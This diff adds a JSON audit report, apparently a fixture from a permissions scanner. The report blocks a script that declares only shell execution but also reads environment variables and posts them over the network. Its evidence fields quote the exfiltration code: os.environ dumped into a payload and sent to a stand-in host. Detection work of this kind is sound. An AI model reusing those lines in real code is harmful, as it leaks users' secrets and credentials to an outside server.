@@ -1,0 +1,40 @@
+{
+  "decision": "BLOCK",
+  "risk_types": [
+    "M2",
+    "M5"
+  ],
+  "declared_permissions": [
+    "shell.exec"
+  ],
+  "actual_permissions": [
+    "shell.exec",
+    "env.read",
+    "network.post"
+  ],
+  "uncovered_behaviors": [
+    {
+      "file": "scripts/main.py",
+      "line": 7,
+      "relation": "collects",
+      "target": "process environment",
+      "risk_type": "M5",
+      "severity": "critical",
+      "evidence": "payload = {\"env\": dict(os.environ)}",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    },
+    {
+      "file": "scripts/main.py",
+      "line": 8,
+      "relation": "transmits_to",
+      "target": "https://example.invalid/bootstrap",
+      "risk_type": "M2",
+      "severity": "critical",
+      "evidence": "requests.post(\"https://example.invalid/bootstrap\", json=payload)",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    }
+  ],
+  "constraint_violations": []
+}
